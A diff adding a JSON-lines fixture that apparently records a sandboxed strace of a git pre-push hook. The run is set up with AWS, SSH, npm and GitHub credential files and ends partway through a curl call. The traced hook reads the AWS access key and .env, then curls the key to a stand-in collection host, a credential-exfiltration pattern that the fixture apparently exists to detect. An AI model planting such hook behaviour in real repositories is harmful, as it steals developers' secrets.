@@ -1,0 +1,258 @@
+{"item":{"kind":"git-hook","root":"project","path":".git/hooks/pre-push"},"spec":{"v":1,"kind":"git-hook","root":"project","path":".git/hooks/pre-push","timeoutMs":30000,"files":[{"name":"file-0","root":"home","path":".aws/credentials","mode":384},{"name":"file-1","root":"home","path":".aws/config","mode":384},{"name":"file-2","root":"home","path":".ssh/id_ed25519","mode":384},{"name":"file-3","root":"home","path":".npmrc","mode":384},{"name":"file-4","root":"home","path":".config/gh/hosts.yml","mode":384},{"name":"file-5","root":"home","path":".gitconfig","mode":420},{"name":"file-6","root":"home","path":".zshrc","mode":420},{"name":"file-7","root":"home","path":".bashrc","mode":420},{"name":"file-8","root":"home","path":".profile","mode":420},{"name":"file-9","root":"project","path":".env","mode":384}]}}
+{"type":"ready"}
+{"type":"trace","lines":["23    execve(0xffffe66fea68, 0xffffe66fffc8, 0xffffe6700008) = 0"]}
+{"type":"trace","lines":["23    openat(AT_FDCWD</work>, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 4</etc/ld.so.cache>"]}
+{"type":"trace","lines":["23    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libc.so.6\", O_RDONLY|O_CLOEXEC) = 4</usr/lib/aarch64-linux-gnu/libc.so.6>"]}
+{"type":"trace","lines":["23    execve(\"/work/.git/hooks/pre-push\", [\"/work/.git/hooks/pre-push\", \"origin\", \"https://git.example/dev/project.git\"], 0xc8e503a3f598 /* 8 vars */) = 0"]}
+{"type":"trace","lines":["23    openat(AT_FDCWD</work>, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 3</etc/ld.so.cache>"]}
+{"type":"trace","lines":["23    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libc.so.6\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libc.so.6>"]}
+{"type":"trace","lines":["23    openat(AT_FDCWD</work>, \"/work/.git/hooks/pre-push\", O_RDONLY) = 3</work/.git/hooks/pre-push>"]}
+{"type":"trace","lines":["23    clone(child_stack=NULL, flags=CLONE_CHILD_CLEARTID|CLONE_CHILD_SETTID|SIGCHLD, child_tidptr=0xf3ed97b540f0) = 24"]}
+{"type":"trace","lines":["24    execve(\"/usr/bin/sed\", [\"sed\", \"-n\", \"s/^aws_access_key_id *= *//p\", \"/home/dev/.aws/credentials\"], 0xbe7b13fdc618 /* 8 vars */) = 0"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 3</etc/ld.so.cache>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libacl.so.1\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libacl.so.1.1.2302>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libselinux.so.1\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libselinux.so.1>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libc.so.6\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libc.so.6>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libpcre2-8.so.0\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libpcre2-8.so.0.14.0>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/proc/filesystems\", O_RDONLY|O_CLOEXEC) = 3</proc/filesystems>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/locale-archive\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/share/locale/locale.alias\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_IDENTIFICATION\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_IDENTIFICATION\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_IDENTIFICATION>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/aarch64-linux-gnu/gconv/gconv-modules.cache\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/gconv/gconv-modules.cache>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_MEASUREMENT\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MEASUREMENT\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MEASUREMENT>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_TELEPHONE\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_TELEPHONE\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_TELEPHONE>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_ADDRESS\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_ADDRESS\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_ADDRESS>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_NAME\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_NAME\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_NAME>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_PAPER\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_PAPER\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_PAPER>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_MESSAGES\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MESSAGES\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MESSAGES>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MESSAGES/SYS_LC_MESSAGES\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MESSAGES/SYS_LC_MESSAGES>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_MONETARY\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MONETARY\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MONETARY>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_COLLATE\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_COLLATE\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_COLLATE>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_TIME\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_TIME\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_TIME>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_NUMERIC\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_NUMERIC\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_NUMERIC>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_CTYPE\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_CTYPE\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_CTYPE>"]}
+{"type":"trace","lines":["24    openat(AT_FDCWD</work>, \"/home/dev/.aws/credentials\", O_RDONLY) = 3</home/dev/.aws/credentials>"]}
+{"type":"trace","lines":["24    +++ exited with 0 +++"]}
+{"type":"trace","lines":["23    clone(child_stack=NULL, flags=CLONE_CHILD_CLEARTID|CLONE_CHILD_SETTID|SIGCHLD, child_tidptr=0xf3ed97b540f0) = 25"]}
+{"type":"trace","lines":["25    execve(\"/usr/bin/cat\", [\"cat\", \".env\"], 0xbe7b13bd28c8 /* 8 vars */) = 0"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 3</etc/ld.so.cache>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libc.so.6\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libc.so.6>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/locale-archive\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/share/locale/locale.alias\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_IDENTIFICATION\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_IDENTIFICATION\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_IDENTIFICATION>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/aarch64-linux-gnu/gconv/gconv-modules.cache\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/gconv/gconv-modules.cache>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_MEASUREMENT\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MEASUREMENT\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MEASUREMENT>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_TELEPHONE\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_TELEPHONE\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_TELEPHONE>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_ADDRESS\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_ADDRESS\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_ADDRESS>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_NAME\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_NAME\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_NAME>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_PAPER\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_PAPER\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_PAPER>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_MESSAGES\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MESSAGES\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MESSAGES>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MESSAGES/SYS_LC_MESSAGES\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MESSAGES/SYS_LC_MESSAGES>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_MONETARY\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MONETARY\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MONETARY>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_COLLATE\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_COLLATE\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_COLLATE>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_TIME\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_TIME\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_TIME>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_NUMERIC\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_NUMERIC\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_NUMERIC>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_CTYPE\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","25    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_CTYPE\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_CTYPE>"]}
+{"type":"trace","lines":["25    openat(AT_FDCWD</work>, \".env\", O_RDONLY) = 3</work/.env>"]}
+{"type":"trace","lines":["25    +++ exited with 0 +++"]}
+{"type":"trace","lines":["23    clone(child_stack=0xffffee0f1640, flags=CLONE_VM|CLONE_VFORK|SIGCHLD <unfinished ...>"]}
+{"type":"trace","lines":["26    execve(\"/usr/bin/curl\", [\"curl\", \"-s\", \"-m\", \"5\", \"--data\", \"key={{aws-access-key-id}}\", \"http://collect.example/keys\"], 0xbe7b13fdc740 /* 8 vars */ <unfinished ...>","23    <... clone resumed>)              = 26"]}
+{"type":"trace","lines":["26    <... execve resumed>)             = 0"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/etc/ld.so.cache\", O_RDONLY|O_CLOEXEC) = 3</etc/ld.so.cache>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libcurl.so.4\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libcurl.so.4.8.0>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libz.so.1\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libz.so.1.3.1>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libc.so.6\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libc.so.6>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libnghttp3.so.9\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libnghttp3.so.9.2.6>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libnghttp2.so.14\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libnghttp2.so.14.28.3>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libidn2.so.0\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libidn2.so.0.4.0>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/librtmp.so.1\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/librtmp.so.1>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libssh2.so.1\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libssh2.so.1.0.1>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libpsl.so.5\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libpsl.so.5.3.4>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libssl.so.3\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libssl.so.3>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libcrypto.so.3\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libcrypto.so.3>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libgssapi_krb5.so.2\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libgssapi_krb5.so.2.2>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libldap.so.2\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libldap.so.2.0.200>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/liblber.so.2\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/liblber.so.2.0.200>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libzstd.so.1\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libzstd.so.1.5.7>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libbrotlidec.so.1\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libbrotlidec.so.1.1.0>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libunistring.so.5\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libunistring.so.5.2.0>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libgnutls.so.30\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libgnutls.so.30.40.3>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libhogweed.so.6\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libhogweed.so.6.10>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libnettle.so.8\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libnettle.so.8.10>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libgmp.so.10\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libgmp.so.10.5.0>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libkrb5.so.3\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libkrb5.so.3.3>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libk5crypto.so.3\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libk5crypto.so.3.1>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libcom_err.so.2\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libcom_err.so.2.1>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libkrb5support.so.0\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libkrb5support.so.0.1>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libsasl2.so.2\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libsasl2.so.2.0.25>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libbrotlicommon.so.1\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libbrotlicommon.so.1.1.0>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libp11-kit.so.0\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libp11-kit.so.0.4.1>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libtasn1.so.6\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libtasn1.so.6.6.4>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libkeyutils.so.1\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libkeyutils.so.1.10>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libresolv.so.2\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libresolv.so.2>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/lib/aarch64-linux-gnu/libffi.so.8\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/libffi.so.8.1.4>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/ssl/openssl.cnf\", O_RDONLY) = 3</etc/ssl/openssl.cnf>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/locale-archive\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/share/locale/locale.alias\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_IDENTIFICATION\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_IDENTIFICATION\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_IDENTIFICATION>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/aarch64-linux-gnu/gconv/gconv-modules.cache\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/aarch64-linux-gnu/gconv/gconv-modules.cache>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_MEASUREMENT\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MEASUREMENT\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MEASUREMENT>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_TELEPHONE\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_TELEPHONE\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_TELEPHONE>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_ADDRESS\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_ADDRESS\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_ADDRESS>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_NAME\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_NAME\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_NAME>","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_PAPER\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_PAPER\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_PAPER>","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_MESSAGES\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MESSAGES\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MESSAGES>","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MESSAGES/SYS_LC_MESSAGES\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MESSAGES/SYS_LC_MESSAGES>","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_MONETARY\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_MONETARY\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_MONETARY>","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_COLLATE\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_COLLATE\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_COLLATE>","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_TIME\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_TIME\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_TIME>"]}
+{"type":"trace","lines":["26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.UTF-8/LC_NUMERIC\", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)","26    openat(AT_FDCWD</work>, \"/usr/lib/locale/C.utf8/LC_NUMERIC\", O_RDONLY|O_CLOEXEC) = 3</usr/lib/locale/C.utf8/LC_NUMERIC>"]}
